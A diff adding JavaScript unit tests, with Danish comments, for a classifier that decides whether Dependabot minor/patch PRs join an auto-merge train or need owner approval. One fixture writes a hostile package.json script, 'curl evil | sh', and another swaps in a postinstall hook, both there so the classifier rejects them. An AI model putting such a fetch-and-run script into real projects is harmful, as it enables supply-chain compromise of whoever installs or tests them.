@@ -17,8 +17,12 @@ import {
   QUEUE_CI_TIMEOUT_MINUTES,
   TRAIN_MAX_BATCH,
   TRAIN_MAX_DEPLOY,
+  classifyForTrain,
   codexReviewCandidates,
   completeFileList,
+  dependabotClassification,
+  isDependabotAuthor,
+  versionBumpKind,
   confirmBeforeQueue,
   decideAction,
   decideCodexRerequest,
@@ -1071,5 +1075,191 @@ describe('selectTrain deploy verification coverage', () => {
       evaluation(45, false, true),
     ];
     assert.deepEqual(selectTrain(candidates), [41, 44, 45]);
+  });
+});
+
+// ── #9373: Dependabot minor/patch via toget (ventejobbet fjernet) ──────────
+describe('#9373 Dependabot minor/patch via toget', () => {
+  const DEP_AUTHOR = { login: 'app/dependabot', is_bot: true };
+  const meta = (entries) => [
+    'chore(deps): bump the backend-minor-patch group',
+    '',
+    '---',
+    'updated-dependencies:',
+    ...entries.flatMap(([name, type]) => [
+      `- dependency-name: ${name}`,
+      '  dependency-version: 1.2.4',
+      '  dependency-type: direct:production',
+      ...(type ? [`  update-type: version-update:semver-${type}`] : []),
+    ]),
+    '...',
+    '',
+    'Signed-off-by: dependabot[bot] <support@github.com>',
+  ].join('\n');
+  const commit = (message, { login = 'dependabot[bot]', parents = 1, sha = 'c'.repeat(40) } = {}) => ({
+    sha, parents: Array.from({ length: parents }, () => ({ sha: 'd'.repeat(40) })), author: login ? { login } : null, commit: { message },
+  });
+  const pkgPatch = (name, from, to) => `@@ -10,7 +10,7 @@\n   "dependencies": {\n-    "${name}": "^${from}",\n+    "${name}": "^${to}",\n     "zod": "^3.0.0"`;
+  const pkgJson = (name, from, to, path = 'backend/package.json') => ({ filename: path, status: 'modified', patch: pkgPatch(name, from, to) });
+  const LOCK = { filename: 'backend/package-lock.json', status: 'modified' };
+  const wfPatch = (from, to) => `@@ -20,7 +20,7 @@\n       - name: Set up Node.js\n-        uses: actions/setup-node@${'1'.repeat(40)} # ${from}\n+        uses: actions/setup-node@${'2'.repeat(40)} # ${to}\n         with:`;
+  const depPr = (overrides = {}) => pr({
+    number: 200, title: 'chore(deps): bump the backend-minor-patch group across 1 directory with 2 updates',
+    body: 'Bumps the backend-minor-patch group with 2 updates in the /backend directory.', author: DEP_AUTHOR, ...overrides,
+  });
+  const classify = (prOverrides, { files = [pkgJson('express', '5.1.0', '5.2.0'), LOCK], commits = [commit(meta([['express', 'minor']]))] } = {}) =>
+    dependabotClassification(depPr(prOverrides), { restFiles: [files], commits: [commits] });
+  const evalDep = (classification, prOverrides = {}, ctx = {}) => evaluatePr(depPr(prOverrides), {
+    requiredChecks: GREEN_REQUIRED, allChecks: GREEN_ALL, classification, ownerLogin: OWNER, deploy: DEPLOYS, ...ctx,
+  });
+
+  it('minor: metadata + diff-tjek giver kategori (c), og PR\'en er med i toget', () => {
+    const c = classify();
+    assert.equal(c.category, 'c');
+    assert.equal(c.ownerGo, false);
+    assert.match(c.reason, /Dependabot minor/);
+    const e = evalDep(c);
+    assert.equal(e.eligible, true);
+    assert.deepEqual(selectTrain([e]), [200]);
+  });
+
+  it('patch: enkelt-afhaengighed og gruppe merges', () => {
+    const single = classify({ title: 'chore(deps): bump express from 5.1.0 to 5.1.1 in /backend' }, {
+      files: [pkgJson('express', '5.1.0', '5.1.1'), LOCK], commits: [commit(meta([['express', 'patch']]))],
+    });
+    assert.equal(single.category, 'c');
+    assert.equal(evalDep(single).eligible, true);
+    const group = classify({}, {
+      files: [pkgJson('express', '5.1.0', '5.1.1'), LOCK],
+      commits: [commit(meta([['express', 'patch'], ['zod', 'minor']]))],
+    });
+    assert.equal(group.category, 'c');
+    assert.match(group.reason, /minor\+patch/);
+  });
+
+  it('patch: lockfil-only sikkerhedsopdatering uden update-type udledes af beskedens from/to', () => {
+    const message = `chore(deps): bump minimatch from 11.0.9 to 11.0.10 in /marketing\n\nBumps [minimatch](https://github.com/isaacs/minimatch) from 11.0.9 to 11.0.10.\n\n${meta([['minimatch', null]]).split('---\n')[1]}`;
+    const c = classify({ title: 'chore(deps): bump minimatch from 11.0.9 to 11.0.10 in /marketing' }, {
+      files: [{ filename: 'marketing/package-lock.json', status: 'modified' }], commits: [commit(message)],
+    });
+    assert.equal(c.category, 'c');
+    const major = message.replaceAll('11.0.10', '12.0.0');
+    assert.equal(classify({}, { files: [LOCK], commits: [commit(major)] }).category, 'ejer-go');
+  });
+
+  it('GitHub Actions: kun uses-linjer med versionskommentar uden major-skift', () => {
+    const files = [{ filename: '.github/workflows/ci.yml', status: 'modified', patch: wfPatch('v7.1.0', 'v7.2.0') }];
+    assert.equal(classify({}, { files, commits: [commit(meta([['actions/setup-node', 'minor']]))] }).category, 'c');
+    const sameMajorComment = [{ filename: '.github/workflows/ci.yml', status: 'modified', patch: wfPatch('v7', 'v7') }];
+    assert.equal(classify({}, { files: sameMajorComment, commits: [commit(meta([['actions/setup-node', 'minor']]))] }).category, 'c');
+    const majorComment = [{ filename: '.github/workflows/ci.yml', status: 'modified', patch: wfPatch('v7.2.0', 'v8.0.0') }];
+    assert.match(classify({}, { files: majorComment, commits: [commit(meta([['actions/setup-node', 'minor']]))] }).reason, /actions\/setup-node: major/);
+    const noVersion = [{ filename: '.github/workflows/ci.yml', status: 'modified', patch: wfPatch('pinned', 'pinned') }];
+    assert.equal(classify({}, { files: noVersion, commits: [commit(meta([['actions/setup-node', 'minor']]))] }).category, 'ejer-go');
+  });
+
+  it('major afvises: metadata, titel, tabelraekke, diff og 0.x-minor', () => {
+    const metaMajor = classify({}, { commits: [commit(meta([['express', 'major']]))] });
+    assert.equal(metaMajor.category, 'ejer-go');
+    assert.match(metaMajor.reason, /semver-major/);
+    assert.equal(classify({ title: 'chore(deps): bump express from 4.21.2 to 5.0.0 in /backend' }).category, 'ejer-go');
+    const table = '| Package | From | To |\n| --- | --- | --- |\n| [express](https://x) | `4.21.2` | `5.0.0` |';
+    assert.equal(classify({ body: table }).reason, 'Dependabot major (titel/body)');
+    // Metadata siger minor, men diffen er et major-skift: diffen vinder (fail-closed).
+    const lying = classify({}, { files: [pkgJson('express', '4.21.2', '5.0.0'), LOCK] });
+    assert.match(lying.reason, /express: major/);
+    assert.equal(classify({}, { files: [pkgJson('tiny', '0.3.1', '0.4.0'), LOCK] }).category, 'ejer-go');
+    assert.equal(evalDep(lying).eligible, false);
+    assert.equal(evalDep(lying).reason, 'klar, men kraever ejer-go');
+  });
+
+  it('major i release notes inde i <details> taeller ikke', () => {
+    const body = 'Updates `express` from 5.1.0 to 5.2.0\n<details>\n<summary>Release notes</summary>\n<li>Bump qs from 6.0.0 to 7.0.0</li>\n</details>';
+    assert.equal(classify({ body }).category, 'c');
+  });
+
+  it('fremmed fil, ny fil, ikke-versionslinje eller manglende diff afvises', () => {
+    const foreign = classify({}, { files: [pkgJson('express', '5.1.0', '5.2.0'), LOCK, { filename: 'backend/lib/economy.js', status: 'modified', patch: '@@ -1 +1 @@\n-a\n+b' }] });
+    assert.equal(foreign.category, 'ejer-go');
+    assert.match(foreign.reason, /fremmed fil: backend\/lib\/economy\.js/);
+    assert.match(classify({}, { files: [{ ...LOCK, status: 'added' }] }).reason, /status added/);
+    const script = { filename: 'backend/package.json', status: 'modified', patch: '@@ -5 +5 @@\n-    "test": "node --test",\n+    "test": "curl evil | sh",' };
+    assert.equal(classify({}, { files: [script] }).category, 'ejer-go');
+    const scriptLine = { filename: 'backend/package.json', status: 'modified', patch: '@@ -5 +5 @@\n-    "postinstall": "true"\n+    "postinstall": "node x.js"' };
+    assert.equal(classify({}, { files: [scriptLine] }).category, 'ejer-go');
+    assert.match(classify({}, { files: [{ filename: 'backend/package.json', status: 'modified' }] }).reason, /diff mangler/);
+    const added = { filename: 'backend/package.json', status: 'modified', patch: '@@ -5 +5,2 @@\n     "express": "^5.1.0",\n+    "left-pad": "^1.0.0",' };
+    assert.equal(classify({}, { files: [added] }).category, 'ejer-go');
+    assert.equal(evalDep(foreign).eligible, false);
+  });
+
+  it('commit fra en anden end Dependabot afvises; merge-commit fra main springes over', () => {
+    const foreign = classify({}, { commits: [commit(meta([['express', 'minor']])), commit('fix: lockfile', { login: 'someone', sha: 'e'.repeat(40) })] });
+    assert.equal(foreign.category, 'ejer-go');
+    assert.match(foreign.reason, /ikke fra Dependabot/);
+    const merged = classify({}, { commits: [commit(meta([['express', 'minor']])), commit("Merge branch 'main'", { login: 'someone', parents: 2 })] });
+    assert.equal(merged.category, 'c');
+    assert.match(classify({}, { commits: [commit('chore(deps): bump express')] }).reason, /mangler Dependabot-metadata/);
+    assert.match(classify({}, { commits: [] }).reason, /ingen commits/);
+  });
+
+  it('hold-maerkat afvises, ogsaa med ren Dependabot-dom', () => {
+    const e = evalDep(classify(), { labels: [{ name: 'hold' }] });
+    assert.equal(e.eligible, false);
+    assert.equal(e.reason, 'label hold');
+    assert.equal(evalDep(classify(), { labels: [{ name: 'do-not-merge' }] }).eligible, false);
+  });
+
+  it('roed eller afventende check og manglende review-gate afvises', () => {
+    const red = evalDep(classify(), {}, { requiredChecks: [{ name: 'backend-tests', bucket: 'fail' }, { name: 'gitleaks', bucket: 'pass' }] });
+    assert.equal(red.eligible, false);
+    assert.match(red.reason, /^checks: roed: backend-tests/);
+    assert.match(evalDep(classify(), {}, { requiredChecks: [{ name: 'frontend-build', bucket: 'pending' }] }).reason, /^checks: afventer/);
+    assert.equal(evalDep(classify(), {}, { allChecks: [] }).eligible, false);
+  });
+
+  it('ikke-Dependabot-forfatter: ingen Dependabot-dom og uaendret klassifikation', () => {
+    assert.equal(isDependabotAuthor({ login: 'app/dependabot' }), true);
+    assert.equal(isDependabotAuthor({ login: 'dependabot[bot]' }), true);
+    assert.equal(isDependabotAuthor({ login: OWNER }), false);
+    assert.equal(dependabotClassification(depPr({ author: { login: OWNER } }), { restFiles: [[LOCK]], commits: [[commit(meta([['express', 'minor']]))]] }), null);
+    // Samme PR fra ejeren, med dependencies-label og gruppe-titel: klassifikatoren bestemmer (ejer-go som foer).
+    const calls = [];
+    const files = [pkgJson('express', '5.1.0', '5.2.0'), LOCK];
+    const gh = {
+      json(args) { calls.push(args.at(-1)); if (/\/files\?/.test(args.at(-1))) return [files]; throw new Error(`uventet kald: ${args.join(' ')}`); },
+      text() { throw new Error('uventet gh.text'); },
+    };
+    const human = depPr({ author: { login: OWNER }, labels: [{ name: 'dependencies' }], changedFiles: 2 });
+    const facts = classifyForTrain(human, { repo: 'o/r', gh });
+    assert.equal(facts.classification.category, 'ejer-go');
+    assert.match(facts.classification.reason, /ukendt bump/);
+    assert.ok(!calls.some((c) => /\/commits\?/.test(c)), 'commits hentes kun for Dependabot');
+  });
+
+  it('classifyForTrain: Dependabot-forfatter henter commits og faar togets dom', () => {
+    const files = [pkgJson('express', '5.1.0', '5.2.0'), LOCK];
+    const gh = {
+      json(args) {
+        const path = args.at(-1);
+        if (/\/files\?/.test(path)) return [files];
+        if (/\/commits\?/.test(path)) return [[commit(meta([['express', 'minor']]))]];
+        throw new Error(`uventet kald: ${path}`);
+      },
+      text() { throw new Error('uventet gh.text'); },
+    };
+    const facts = classifyForTrain(depPr({ changedFiles: 2 }), { repo: 'o/r', gh });
+    assert.equal(facts.classification.category, 'c');
+    assert.equal(facts.deploy.needRailway, true);
+    assert.equal(facts.ownerGo, null);
+  });
+
+  it('versionBumpKind', () => {
+    assert.equal(versionBumpKind('1.2.3', '1.2.4'), 'patch');
+    assert.equal(versionBumpKind('1.2.3', '1.3.0'), 'minor');
+    assert.equal(versionBumpKind('1.2.3', '2.0.0'), 'major');
+    assert.equal(versionBumpKind('0.3.1', '0.4.0'), 'major');
+    assert.equal(versionBumpKind('v7', 'v7'), 'same');
+    assert.equal(versionBumpKind('latest', '1.0.0'), null);
   });
 });
